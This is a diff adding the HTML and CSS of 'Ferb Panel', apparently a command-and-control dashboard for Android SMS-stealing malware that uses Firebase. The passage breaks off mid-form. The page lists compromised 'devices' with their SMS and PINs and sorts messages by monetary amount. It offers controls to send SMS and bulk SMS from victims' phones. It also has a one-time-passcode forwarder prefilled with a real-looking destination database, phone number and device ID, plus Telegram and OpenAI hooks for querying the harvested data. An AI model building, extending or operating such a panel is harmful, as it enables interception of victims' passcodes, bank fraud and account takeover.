@@ -1,0 +1,3929 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Ferb Panel · Firebase</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Outfit:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --bg: #0a0c10;
+      --surface: #12151c;
+      --surface-elevated: #181c26;
+      --surface-hover: #1e232f;
+      --border: #2a3142;
+      --text: #e8eaef;
+      --text-muted: #8b92a3;
+      --accent: #7c6cf8;
+      --accent-dim: #5b4cdb;
+      --success: #34d399;
+      --danger: #f87171;
+      --battery-low: #fbbf24;
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    html { min-height: 100%; }
+    body {
+      margin: 0;
+      min-height: 100vh;
+      overflow-y: auto;
+      overflow-x: hidden;
+      font-family: 'Outfit', sans-serif;
+      background: radial-gradient(1200px 600px at 10% -10%, rgba(124, 108, 248, 0.08), transparent), var(--bg);
+      color: var(--text);
+      line-height: 1.45;
+    }
+    .app {
+      max-width: 1760px;
+      margin: 0 auto;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      padding: 0.65rem 0.85rem 1.25rem;
+      gap: 0.5rem;
+      overflow: visible;
+    }
+    .app-header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 0.75rem;
+      flex-shrink: 0;
+    }
+    .brand h1 { font-size: 1.2rem; font-weight: 700; letter-spacing: -0.03em; }
+    .brand .tagline { font-size: 0.75rem; color: var(--text-muted); margin-top: 0.1rem; }
+    .btn {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 0.35rem;
+      padding: 0.45rem 0.85rem;
+      border-radius: 8px;
+      font-family: inherit;
+      font-size: 0.82rem;
+      font-weight: 600;
+      cursor: pointer;
+      border: none;
+      transition: background 0.15s, transform 0.08s;
+      white-space: nowrap;
+    }
+    .btn:active { transform: scale(0.98); }
+    .btn-primary { background: linear-gradient(165deg, var(--accent), var(--accent-dim)); color: white; }
+    .btn-primary:hover { filter: brightness(1.06); }
+    .btn-success { background: var(--success); color: #042f23; }
+    .btn-success:hover { filter: brightness(1.05); }
+    .btn-ghost { background: var(--surface-elevated); color: var(--text); border: 1px solid var(--border); }
+    .btn-ghost:hover { background: var(--surface-hover); border-color: #3d4659; }
+    .btn:disabled { opacity: 0.45; cursor: not-allowed; }
+    .btn-sm { padding: 0.32rem 0.55rem; font-size: 0.78rem; }
+    .connection-shell { flex-shrink: 0; }
+    .connection-bar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 0.35rem 0.55rem;
+      padding: 0.45rem 0.65rem;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 10px;
+    }
+    .connection-bar .toggle-live { font-size: 0.8rem; }
+    .connection-bar .toggle-live span { font-weight: 600; }
+    #btnToggleConnection {
+      font-weight: 700;
+      padding: 0.4rem 0.7rem;
+    }
+    #connectionToggleChevron {
+      display: inline-block;
+      width: 1em;
+      font-size: 0.75rem;
+      opacity: 0.85;
+    }
+    .control-dock {
+      flex-shrink: 0;
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      padding: 0.65rem 0.85rem;
+      display: flex;
+      flex-direction: column;
+      gap: 0.5rem;
+      margin-top: 0.35rem;
+    }
+    .dock-grid {
+      display: grid;
+      grid-template-columns: 1fr minmax(160px, 220px);
+      gap: 0.65rem;
+      align-items: end;
+    }
+    @media (max-width: 900px) {
+      .dock-grid { grid-template-columns: 1fr; }
+    }
+    .dock-block label {
+      display: block;
+      font-size: 0.72rem;
+      font-weight: 600;
+      text-transform: uppercase;
+      letter-spacing: 0.04em;
+      color: var(--text-muted);
+      margin-bottom: 0.28rem;
+    }
+    .dock-block textarea {
+      width: 100%;
+      min-height: 2.6rem;
+      max-height: 4.2rem;
+      padding: 0.45rem 0.55rem;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.78rem;
+      resize: vertical;
+      line-height: 1.35;
+    }
+    .dock-block textarea:focus, .dock-block input:focus, select:focus, .search-inp:focus {
+      outline: none;
+      border-color: var(--accent);
+      box-shadow: 0 0 0 2px rgba(124, 108, 248, 0.2);
+    }
+    .dock-block input[type="text"] {
+      width: 100%;
+      padding: 0.45rem 0.55rem;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      color: var(--text);
+      font-size: 0.82rem;
+    }
+    .dock-actions {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.35rem;
+      margin-top: 0.4rem;
+      align-items: center;
+    }
+    .dock-toolbar {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 0.5rem 0.75rem;
+      padding-top: 0.15rem;
+      border-top: 1px solid var(--border);
+    }
+    .toggle-live {
+      display: inline-flex;
+      align-items: center;
+      gap: 0.4rem;
+      font-size: 0.82rem;
+      cursor: pointer;
+      user-select: none;
+    }
+    .toggle-live input { accent-color: var(--accent); width: 1rem; height: 1rem; }
+    .dock-status { font-size: 0.78rem; color: var(--text-muted); font-family: 'JetBrains Mono', monospace; max-width: 100%; overflow: hidden; text-overflow: ellipsis; }
+    .live-dot { font-size: 0.75rem; color: var(--success); }
+    .live-dot.hidden { display: none; }
+    .dock-spacer { flex: 1; min-width: 0.5rem; }
+    .dock-telegram {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: flex-end;
+      gap: 0.4rem 0.55rem;
+      padding: 0.45rem 0.5rem;
+      background: var(--bg);
+      border-radius: 8px;
+      border: 1px solid var(--border);
+    }
+    .dock-label {
+      font-size: 0.7rem;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--text-muted);
+      width: 100%;
+      margin-bottom: -0.15rem;
+    }
+    .inp-compact { min-width: 100px; max-width: 160px; flex: 1; }
+    .dock-telegram input.inp-compact {
+      padding: 0.38rem 0.5rem;
+      border-radius: 6px;
+      border: 1px solid var(--border);
+      background: var(--surface);
+      color: var(--text);
+      font-size: 0.8rem;
+    }
+    .dock-telegram select {
+      padding: 0.38rem 0.45rem;
+      border-radius: 6px;
+      border: 1px solid var(--border);
+      background: var(--surface);
+      color: var(--text);
+      font-size: 0.78rem;
+    }
+    .ai-dock {
+      margin-top: 0.35rem;
+    }
+    .ai-dock-head {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 0.4rem 0.65rem;
+      margin-bottom: 0.45rem;
+    }
+    .ai-dock-head .dock-label { margin-bottom: 0; width: auto; }
+    .ai-input-row {
+      display: flex;
+      flex-direction: column;
+      gap: 0.35rem;
+    }
+    .ai-dock textarea {
+      width: 100%;
+      min-height: 3rem;
+      max-height: 8rem;
+      padding: 0.45rem 0.55rem;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.78rem;
+      resize: vertical;
+      line-height: 1.4;
+    }
+    .ai-transcript {
+      margin-top: 0.45rem;
+      max-height: 220px;
+      overflow-y: auto;
+      padding: 0.45rem 0.55rem;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      font-size: 0.78rem;
+      line-height: 1.4;
+    }
+    .ai-msg { margin-bottom: 0.55rem; word-break: break-word; }
+    .ai-msg:last-child { margin-bottom: 0; }
+    .ai-msg .role {
+      font-size: 0.68rem;
+      font-weight: 700;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+      color: var(--accent);
+      margin-bottom: 0.15rem;
+    }
+    .ai-msg.user .role { color: var(--success); }
+    .ai-msg .body { font-family: 'JetBrains Mono', monospace; white-space: pre-wrap; }
+    .load-status-line { font-size: 0.75rem; color: var(--text-muted); }
+    .sources-line { font-size: 0.72rem; color: var(--text-muted); opacity: 0.9; word-break: break-all; }
+    .stats {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 0.35rem 0.65rem;
+      flex-shrink: 0;
+      align-items: center;
+    }
+    .stat {
+      background: var(--surface);
+      padding: 0.35rem 0.65rem;
+      border-radius: 8px;
+      border: 1px solid var(--border);
+      font-size: 0.78rem;
+    }
+    .stat strong { color: var(--accent); font-weight: 600; }
+    .stat .stat-online { color: var(--success); }
+    .stat .stat-offline { color: var(--text-muted); }
+    .category-header { padding: 0.45rem 0.75rem; font-size: 0.72rem; font-weight: 600; color: var(--text-muted); text-transform: uppercase; letter-spacing: 0.05em; border-bottom: 1px solid var(--border); background: var(--bg); }
+    .category-header.online-cat { color: var(--success); }
+    .category-header.offline-cat { color: var(--text-muted); }
+    .main-workspace {
+      flex: none;
+      display: flex;
+      flex-direction: column;
+      gap: 0.45rem;
+      overflow: visible;
+      padding-bottom: 0.5rem;
+    }
+    .main-grid {
+      display: grid;
+      grid-template-columns: minmax(220px, 280px) minmax(0, 1fr);
+      gap: 0.6rem;
+      align-items: start;
+      min-height: min(75vh, 900px);
+    }
+    @media (max-width: 1000px) {
+      .main-grid { grid-template-columns: 1fr; min-height: 400px; }
+    }
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--border);
+      border-radius: 12px;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      min-height: min(70vh, 800px);
+      height: auto;
+    }
+    #clientsPanel {
+      max-width: 280px;
+    }
+    @media (max-width: 1000px) {
+      #clientsPanel { max-width: none; }
+    }
+    .panel-header {
+      padding: 0.5rem 0.65rem;
+      border-bottom: 1px solid var(--border);
+      font-weight: 600;
+      font-size: 0.88rem;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 0.4rem;
+      flex-wrap: wrap;
+      background: var(--surface-elevated);
+    }
+    .panel-header-actions { display: flex; flex-wrap: wrap; align-items: center; gap: 0.35rem; }
+    .form-row { margin-bottom: 0.55rem; }
+    .form-row label { display: block; font-size: 0.78rem; color: var(--text-muted); margin-bottom: 0.2rem; }
+    input[type="text"], input[type="url"], input[type="number"], textarea, select {
+      width: 100%;
+      padding: 0.45rem 0.55rem;
+      border-radius: 6px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      color: var(--text);
+      font-family: inherit;
+      font-size: 0.85rem;
+    }
+    textarea { min-height: 64px; resize: vertical; }
+    .search-inp {
+      width: 100%;
+      padding: 0.38rem 0.5rem;
+      border-radius: 6px;
+      border: 1px solid var(--border);
+      background: var(--bg);
+      color: var(--text);
+      font-family: 'JetBrains Mono', monospace;
+      font-size: 0.8rem;
+    }
+    .search-inp::placeholder { color: var(--text-muted); }
+    .clients-list {
+      flex: 1 1 auto;
+      overflow-y: auto;
+      min-height: 180px;
+      max-height: min(65vh, 720px);
+      -webkit-overflow-scrolling: touch;
+    }
+    .client-row {
+      display: grid;
+      grid-template-columns: 1fr 70px 80px;
+      gap: 0.5rem;
+      padding: 0.6rem 1rem;
+      border-bottom: 1px solid var(--border);
+      cursor: pointer;
+      align-items: center;
+      font-size: 0.85rem;
+      transition: background 0.15s;
+    }
+    .client-row:hover { background: var(--surface-hover); }
+    .client-row.selected { background: rgba(124, 108, 248, 0.14); border-left: 3px solid var(--accent); }
+    .client-row { grid-template-columns: minmax(0, 1fr) auto auto; }
+    .client-id-copy { cursor: pointer; text-decoration: underline dotted; text-underline-offset: 3px; color: var(--text-muted); }
+    .client-id-copy:hover { color: var(--accent); }
+    .client-info { display: flex; flex-direction: column; gap: 0.15rem; min-width: 0; }
+    .client-name { font-weight: 600; color: var(--text); }
+    .client-id { font-family: 'JetBrains Mono', monospace; font-size: 0.8rem; color: var(--text-muted); word-break: break-all; }
+    .battery { font-weight: 500; text-align: right; }
+    .battery.high { color: var(--success); }
+    .battery.mid { color: var(--battery-low); }
+    .battery.low { color: var(--danger); }
+    .status-dot { width: 8px; height: 8px; border-radius: 50%; display: inline-block; margin-right: 4px; }
+    .status-dot.online { background: var(--success); }
+    .status-dot.offline { background: var(--text-muted); }
+    .messages-panel {
+      min-width: 0;
+      min-height: min(70vh, 800px);
+    }
+    .messages-panel .panel-body {
+      flex: 1 1 auto;
+      overflow-y: auto;
+      padding: 0.5rem 0.6rem;
+      min-height: 160px;
+      max-height: min(42vh, 480px);
+      -webkit-overflow-scrolling: touch;
+    }
+    .message-card {
+      background: var(--bg);
+      border: 1px solid var(--border);
+      border-radius: 8px;
+      padding: 0.75rem 1rem;
+      margin-bottom: 0.5rem;
+      font-size: 0.85rem;
+    }
+    .message-card .meta { display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.4rem; flex-wrap: wrap; gap: 0.25rem; }
+    .message-card .sender { font-family: 'JetBrains Mono', monospace; font-weight: 500; color: var(--accent); }
+    .message-card .dateTime { color: var(--text-muted); font-size: 0.8rem; }
+    .message-card .type { font-size: 0.75rem; padding: 0.15rem 0.4rem; border-radius: 4px; background: var(--surface); color: var(--text-muted); }
+    .message-card .source-badge { background: var(--accent-dim); color: white; margin-left: 0.25rem; }
+    .message-card .amount-badge { font-family: 'JetBrains Mono', monospace; font-weight: 600; color: var(--success, #22c55e); margin-right: 0.35rem; }
+    .message-card .message { color: var(--text); white-space: pre-wrap; word-break: break-word; }
+    .message-card .all-fields { margin-top: 0.5rem; padding-top: 0.5rem; border-top: 1px solid var(--border); font-size: 0.8rem; color: var(--text-muted); }
+    .message-card .all-fields dt { font-weight: 500; color: var(--text); margin-top: 0.25rem; }
+    .message-card .all-fields dd { margin-left: 0; word-break: break-word; }
+    .client-detail { padding: 0.6rem 0.75rem; background: var(--bg); border-radius: 8px; margin-bottom: 0.35rem; font-size: 0.82rem; max-height: min(220px, 28vh); overflow-y: auto; }
+    .client-detail.client-detail-collapsed { display: none !important; }
+    .client-detail .detail-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 0.75rem; flex-wrap: wrap; gap: 0.5rem; }
+    .client-detail .detail-section { margin-bottom: 1rem; }
+    .client-detail .detail-section h4 { font-size: 0.9rem; color: var(--accent); margin-bottom: 0.5rem; }
+    .client-detail .device-message-item { background: var(--surface); border-radius: 6px; padding: 0.5rem 0.75rem; margin-bottom: 0.4rem; font-size: 0.8rem; border-left: 3px solid var(--accent-dim); }
+    .client-detail .device-message-item .msg-meta { color: var(--text-muted); margin-bottom: 0.25rem; }
+    .client-detail dt { color: var(--text-muted); margin-top: 0.35rem; }
+    .client-detail dd { margin-left: 0; }
+    .empty-state { padding: 1.25rem; text-align: center; color: var(--text-muted); font-size: 0.88rem; border: 1px dashed var(--border); border-radius: 12px; background: var(--surface); flex: 1; min-height: 0; display: flex; flex-direction: column; align-items: center; justify-content: center; }
+    .empty-state p { margin-top: 0.35rem; max-width: 28rem; line-height: 1.5; }
+    .hidden { display: none !important; }
+    .tabs { display: flex; gap: 0.3rem; margin-bottom: 0.55rem; flex-wrap: wrap; }
+    .tab { padding: 0.4rem 0.75rem; border-radius: 8px; background: var(--bg); border: 1px solid var(--border); color: var(--text-muted); cursor: pointer; font-size: 0.8rem; font-weight: 600; }
+    .tab:hover { color: var(--text); }
+    .tab.active { background: var(--accent); color: white; border-color: var(--accent); }
+    .tab-content { display: none; }
+    .tab-content.active { display: block; }
+    #sendMsgPanel { scroll-margin-top: 0.5rem; }
+    .send-msg-panel {
+      padding: 0.75rem 0.85rem 1rem;
+      border-top: 1px solid var(--border);
+      background: var(--bg);
+      flex: 0 0 auto;
+      overflow: visible;
+      min-height: min(480px, 52vh);
+    }
+    .send-msg-panel h3 { font-size: 0.88rem; margin-bottom: 0.5rem; color: var(--text-muted); font-weight: 600; }
+    .push-fast-row label { font-weight: 600; color: var(--text); }
+    .push-fast-input-row {
+      display: flex;
+      gap: 0.5rem;
+      align-items: stretch;
+      margin-top: 0.25rem;
+    }
+    .push-fast-input-row .push-fast-input {
+      flex: 1;
+      font-size: 1.1rem;
+      padding: 0.65rem 0.8rem;
+      min-height: 3rem;
+      font-family: 'JetBrains Mono', monospace;
+    }
+    .push-fast-input-row--msg { align-items: flex-start; }
+    .push-fast-textarea {
+      flex: 1;
+      min-height: 160px;
+      max-height: 280px;
+      font-size: 1.05rem;
+      line-height: 1.5;
+      padding: 0.65rem 0.8rem;
+      resize: vertical;
+      font-family: inherit;
+    }
+    .push-fast-side-btns {
+      display: flex;
+      flex-direction: column;
+      gap: 0.35rem;
+      flex-shrink: 0;
+      align-self: flex-start;
+    }
+    .push-fast-side-btns .btn-paste,
+    .push-fast-side-btns .btn-clear-field {
+      padding: 0.5rem 0.85rem;
+      font-weight: 700;
+      min-width: 4.75rem;
+    }
+    .push-fast-side-btns .btn-clear-field { font-weight: 600; opacity: 0.95; }
+    .btn-push-send {
+      flex: 1;
+      padding: 0.95rem 1.25rem;
+      font-size: 1.15rem;
+      font-weight: 700;
+    }
+    .push-fast-actions {
+      display: flex;
+      gap: 0.5rem;
+      align-items: stretch;
+      margin-top: 0.65rem;
+    }
+    .push-fast-meta { font-size: 0.72rem; color: var(--text-muted); margin-top: 0.5rem; line-height: 1.4; }
+    .form-row-inline-format { display: flex; align-items: center; gap: 0.5rem; flex-wrap: wrap; margin-bottom: 0.35rem; }
+    .form-row-inline-format label { margin: 0; font-size: 0.78rem; color: var(--text-muted); }
+    .form-row-inline-format select { width: auto; min-width: 140px; }
+    .toast { position: fixed; bottom: 1.5rem; right: 1.5rem; padding: 0.75rem 1.25rem; border-radius: 8px; font-size: 0.9rem; z-index: 100; box-shadow: 0 4px 12px rgba(0,0,0,0.3); }
+    .toast.success { background: var(--success); color: white; }
+    .toast.error { background: var(--danger); color: white; }
+    .detected-structure { font-size: 0.76rem; color: var(--text-muted); margin-top: 0.35rem; line-height: 1.4; }
+    .filter-row { display: flex; align-items: center; gap: 0.5rem; flex-wrap: wrap; margin-bottom: 0.5rem; }
+    .filter-row select { width: auto; min-width: 100px; }
+    .device-comment { margin-top: 0.5rem; }
+    .device-comment textarea { min-height: 60px; font-size: 0.85rem; }
+    .device-comment .btn { margin-top: 0.35rem; }
+    .form-pages-wrap { margin-top: 0.5rem; }
+    .btn-form-pages-login { width: 100%; margin-bottom: 0.5rem; padding: 0.55rem 1rem; font-weight: 700; }
+    .form-pages-panel { border: 1px solid var(--border); border-radius: 10px; padding: 0.65rem 0.75rem; background: var(--surface); }
+    .form-pages-panel.hidden { display: none !important; }
+    .fp-block { margin-bottom: 0.85rem; }
+    .fp-block h5 { font-size: 0.8rem; color: var(--accent); margin-bottom: 0.35rem; text-transform: uppercase; letter-spacing: 0.04em; }
+    .fp-dl { display: grid; grid-template-columns: minmax(100px, 140px) 1fr; gap: 0.25rem 0.75rem; font-size: 0.82rem; }
+    .fp-dl dt { color: var(--text-muted); word-break: break-word; }
+    .fp-dl dd { margin: 0; word-break: break-word; }
+    .json-chunk { margin: 0.35rem 0 0; padding: 0.5rem 0.65rem; font-size: 0.72rem; max-height: 220px; overflow: auto; background: var(--bg-elevated, #1a1d24); border-radius: 6px; border: 1px solid var(--border, #333); white-space: pre-wrap; word-break: break-word; }
+    .fp-secret code { font-family: 'JetBrains Mono', monospace; font-size: 0.9rem; }
+  </style>
+</head>
+<body>
+  <div class="app">
+    <header class="app-header">
+      <div class="brand">
+        <h1>Ferb Panel</h1>
+        <p class="tagline">Firebase Realtime Database · devices &amp; SMS</p>
+      </div>
+    </header>
+
+    <div class="connection-shell">
+      <div class="connection-bar">
+        <button type="button" class="btn btn-ghost btn-sm" id="btnToggleConnection" aria-expanded="false" title="Show or hide Firebase URL and Telegram controls">
+          <span id="connectionToggleChevron">▶</span> Connection &amp; Telegram
+        </button>
+        <label class="toggle-live" title="SSE + ~1s full JSON poll (same as Refresh; needs panel_server for SSE)">
+          <input type="checkbox" id="chkLiveWatch" checked />
+          <span>Live</span>
+        </label>
+        <span id="liveWatchStatus" class="dock-status">Off</span>
+        <span id="liveIndicator" class="live-dot hidden" title="Streaming">●</span>
+        <button type="button" class="btn btn-ghost btn-sm" id="btnDockRefresh" title="Re-fetch from Firebase">Refresh data</button>
+        <button type="button" class="btn btn-ghost btn-sm" id="btnFocusClients" title="Scroll to devices">Devices</button>
+        <button type="button" class="btn btn-ghost btn-sm" id="btnFocusSend" title="Scroll to Send SMS">Send SMS</button>
+      </div>
+
+      <section id="connectionDockExpand" class="control-dock hidden" aria-label="Firebase URL and Telegram (optional)">
+        <div class="dock-grid">
+          <div class="dock-block dock-urls">
+            <label for="firebaseUrls">Firebase URL — one per line</label>
+            <textarea id="firebaseUrls" rows="2" placeholder="https://your-app-default-rtdb.firebaseio.com"></textarea>
+            <div class="dock-actions">
+              <button type="button" class="btn btn-primary" id="btnLoadFirebase" title="Fetch JSON from each URL">Load Firebase</button>
+              <button type="button" class="btn btn-ghost btn-sm" id="btnClearUrls" title="Clear URL box">Clear URLs</button>
+            </div>
+          </div>
+          <div class="dock-block dock-auth">
+            <label for="firebaseAuth">Auth token</label>
+            <input type="text" id="firebaseAuth" placeholder="Optional · ?auth= for all URLs" autocomplete="off" />
+          </div>
+        </div>
+        <div class="dock-telegram">
+          <span class="dock-label">Telegram → Firebase (TELEGRAM_API_ID / TELEGRAM_API_HASH in .env)</span>
+          <input type="text" class="inp-compact" id="telegramChannelId" placeholder="Channel ID (optional)" title="Override channel; else env default" />
+          <select id="telegramSimSlot" title="SIM slot in Firebase from field">
+            <option value="0">SIM 1</option>
+            <option value="1">SIM 2</option>
+            <option value="2">SIM 3</option>
+            <option value="3">SIM 4</option>
+          </select>
+          <select id="telegramSmsToFormat" title="to field format">
+            <option value="auto">to: auto</option>
+            <option value="digits10">to: 10 digit</option>
+            <option value="e164_in">to: +91</option>
+          </select>
+          <button type="button" class="btn btn-success btn-sm" id="btnTelegramStart">Start</button>
+          <button type="button" class="btn btn-ghost btn-sm" id="btnTelegramStop">Stop</button>
+          <span id="telegramStatus" class="dock-status">Stopped</span>
+        </div>
+        <div class="dock-telegram" style="margin-top: 0.5rem; flex-wrap: wrap;">
+          <span class="dock-label">Firebase OTP forwarder — <strong>source</strong> = loaded Firebase + device below; first URL field is <strong>destination</strong> only</span>
+          <input type="text" class="inp-compact" id="fbOtpDestUrl" placeholder="Destination Firebase URL (not the loaded source)" title="Where to push the OTP (webhook / user_data / etc.) — must NOT be confused with the Firebase URL you loaded above" value="https://my-awe-f9d5c-default-rtdb.firebaseio.com" style="min-width: 280px;" />
+          <input type="text" class="inp-compact" id="fbOtpDestAuth" placeholder="Dest auth token (optional)" title="Auth token for destination Firebase (if required)" value="" style="min-width: 180px;" />
+          <input type="text" class="inp-compact" id="fbOtpDestPhone" placeholder="Recipient phone" title="Phone number that receives the forwarded OTP" value="8601905335" style="min-width: 130px;" />
+          <input type="text" class="inp-compact" id="fbOtpDestDevice" placeholder="Destination device ID" title="Device on the destination Firebase that sends the SMS" value="b72ded7e50b1372b" style="min-width: 200px;" />
+          <button type="button" class="btn btn-success btn-sm" id="btnFbOtpStart">Start OTP listen</button>
+          <button type="button" class="btn btn-ghost btn-sm" id="btnFbOtpStop">Stop</button>
+          <span id="fbOtpStatus" class="dock-status">Stopped</span>
+        </div>
+      </section>
+
+      <section class="control-dock ai-dock" aria-label="OpenAI assistant">
+        <div class="ai-dock-head">
+          <span class="dock-label">OpenAI</span>
+          <span id="aiStatus" class="dock-status">Checking…</span>
+          <span class="dock-status" style="opacity:0.85;">Uses JSON from loaded Firebase sources only</span>
+          <span class="dock-spacer"></span>
+          <button type="button" class="btn btn-ghost btn-sm" id="btnAiClear" title="Clear conversation">Clear chat</button>
+        </div>
+        <div class="ai-input-row">
+          <textarea id="aiInput" placeholder="Ask about devices/PINs/SMS in your loaded Firebase data… (Ctrl/Cmd+Enter to send)" rows="2"></textarea>
+          <div class="dock-actions" style="margin-top: 0;">
+            <button type="button" class="btn btn-primary btn-sm" id="btnAiSend">Send</button>
+          </div>
+        </div>
+        <div id="aiTranscript" class="ai-transcript" hidden></div>
+      </section>
+
+      <p id="loadStatus" class="load-status-line"></p>
+      <p id="sourcesList" class="sources-line"></p>
+    </div>
+
+    <div class="main-workspace">
+    <div id="statsRow" class="stats hidden">
+      <div class="stat">Sources: <strong id="sourceCount">0</strong></div>
+      <div class="stat">Devices: <strong id="clientCount">0</strong></div>
+      <div class="stat">Online: <strong id="onlineCount" class="stat-online">0</strong></div>
+      <div class="stat">Offline: <strong id="offlineCount" class="stat-offline">0</strong></div>
+      <div class="stat">Messages: <strong id="messageCount">0</strong></div>
+      <div class="stat">Filter: <span id="detectedStructure">All / Online / Offline</span></div>
+    </div>
+
+    <div id="mainContent" class="main-grid hidden">
+      <div class="panel" id="clientsPanel">
+        <div class="panel-header">
+          Clients / Devices
+          <div class="panel-header-actions">
+            <input type="text" class="search-inp" id="clientSearch" placeholder="Search…" style="max-width: 140px;" />
+            <button type="button" class="btn btn-ghost btn-sm" id="btnClientsTop" title="Scroll to top">↑</button>
+          </div>
+        </div>
+        <div class="filter-row" id="statusFilterRow">
+          <label style="font-size: 0.85rem; color: var(--text-muted);">Status:</label>
+          <select id="statusFilter">
+            <option value="all">All</option>
+            <option value="online">Online</option>
+            <option value="offline">Offline</option>
+          </select>
+        </div>
+        <div class="filter-row" id="detailsBtnRow" style="display: none;">
+          <button type="button" class="btn btn-ghost" id="btnViewDetails">View details</button>
+        </div>
+        <div id="clientDetailBox" class="client-detail client-detail-collapsed hidden"></div>
+        <div class="device-comment hidden" id="deviceCommentWrap" style="padding: 0 1rem 0.5rem;">
+          <label style="font-size: 0.85rem; color: var(--text-muted);">Comment for this device</label>
+          <textarea id="deviceComment" placeholder="Add a note..."></textarea>
+          <button type="button" class="btn btn-ghost" id="saveDeviceComment">Save comment</button>
+        </div>
+        <div class="clients-list" id="clientsList"></div>
+      </div>
+      <div class="panel messages-panel">
+        <div class="panel-header">
+          Messages
+          <div class="panel-header-actions">
+            <select id="messageViewMode" style="width: auto; min-width: 120px;">
+              <option value="device">This device</option>
+              <option value="all">All devices</option>
+              <option value="amount">All devices · by amount</option>
+            </select>
+            <input type="text" class="search-inp" id="messageSearch" placeholder="Filter…" style="max-width: 120px;" />
+            <button type="button" class="btn btn-ghost btn-sm" id="btnRefreshMessages" title="Refresh messages for selected device (fast subtree) — Shift+click full DB">Refresh</button>
+            <button type="button" class="btn btn-ghost btn-sm" id="btnScrollSend" title="Go to Send SMS">Send ↓</button>
+          </div>
+        </div>
+        <div class="panel-body" id="messagesList"></div>
+        <div class="send-msg-panel" id="sendMsgPanel">
+          <h3>Send message</h3>
+          <div class="tabs">
+            <button type="button" class="tab active" data-tab="push">Push SMS to device</button>
+            <button type="button" class="tab" data-tab="add">Add to message history</button>
+          </div>
+          <div id="tabPush" class="tab-content active">
+            <p id="pushMethodNote" class="detected-structure" style="margin-bottom: 0.45rem;"></p>
+            <div class="form-row">
+              <label>Device</label>
+              <select id="pushDeviceId"><option value="">Select device</option></select>
+            </div>
+            <div class="form-row push-fast-row">
+              <label for="pushTo">Phone number</label>
+              <div class="push-fast-input-row">
+                <input type="text" id="pushTo" class="push-fast-input" placeholder="+91… or 10 digits" autocomplete="tel" inputmode="tel" />
+                <div class="push-fast-side-btns">
+                  <button type="button" class="btn btn-ghost btn-paste" id="btnPastePushTo" title="Paste from clipboard">Paste</button>
+                  <button type="button" class="btn btn-ghost btn-clear-field" id="btnClearPushTo" title="Clear phone number">Clear</button>
+                </div>
+              </div>
+            </div>
+            <div class="form-row form-row-inline-format">
+              <label for="smsToFormat">Firebase <code>to</code> format</label>
+              <select id="smsToFormat" title="Format for Firebase to field">
+                <option value="auto">Auto</option>
+                <option value="digits10">10 digits</option>
+                <option value="e164_in">+91</option>
+              </select>
+            </div>
+            <p id="smsToFormatHint" class="detected-structure" style="margin-bottom: 0.45rem;"></p>
+            <div class="form-row push-fast-row">
+              <label for="pushMessage">Message</label>
+              <div class="push-fast-input-row push-fast-input-row--msg">
+                <textarea id="pushMessage" class="push-fast-textarea" rows="8" placeholder="SMS body — paste here" spellcheck="false"></textarea>
+                <div class="push-fast-side-btns">
+                  <button type="button" class="btn btn-ghost btn-paste" id="btnPastePushMessage" title="Paste from clipboard">Paste</button>
+                  <button type="button" class="btn btn-ghost btn-clear-field" id="btnClearPushMessage" title="Clear message">Clear</button>
+                </div>
+              </div>
+            </div>
+            <div class="push-fast-actions">
+              <button type="button" class="btn btn-success btn-push-send" id="btnPushSms">Send SMS</button>
+            </div>
+            <div class="form-row" style="margin-top: 0.5rem;">
+              <label for="bulkSmsTo">Bulk SMS sender (all devices)</label>
+              <div class="push-fast-input-row">
+                <input type="text" id="bulkSmsTo" class="push-fast-input" placeholder="+91… or 10 digits" autocomplete="tel" inputmode="tel" />
+                <div class="push-fast-side-btns">
+                  <button type="button" class="btn btn-ghost btn-paste" id="btnPasteBulkSmsTo" title="Paste from clipboard">Paste</button>
+                  <button type="button" class="btn btn-ghost btn-clear-field" id="btnClearBulkSmsTo" title="Clear number">Clear</button>
+                </div>
+              </div>
+            </div>
+            <div class="push-fast-actions" style="margin-top: 0.4rem;">
+              <button type="button" class="btn btn-primary" id="btnStartBulkSms">Start bulk send</button>
+              <button type="button" class="btn btn-ghost" id="btnStopBulkSms" disabled>Stop</button>
+            </div>
+            <p id="bulkSmsStatus" class="detected-structure" style="margin: 0.3rem 0 0.2rem;"></p>
+            <p class="detected-structure" style="margin: 0 0 0.35rem; font-size: 0.9em;">Bulk uses the <strong>Message</strong> box as a template (optional). Leave it empty to send each device’s ID as the SMS text. Placeholders: <code>{deviceId}</code> (row key), <code>{ultraId}</code> (Ultra <code>user_data…device</code> when set), <code>{composite}</code> (e.g. <code>0_-abc</code>).</p>
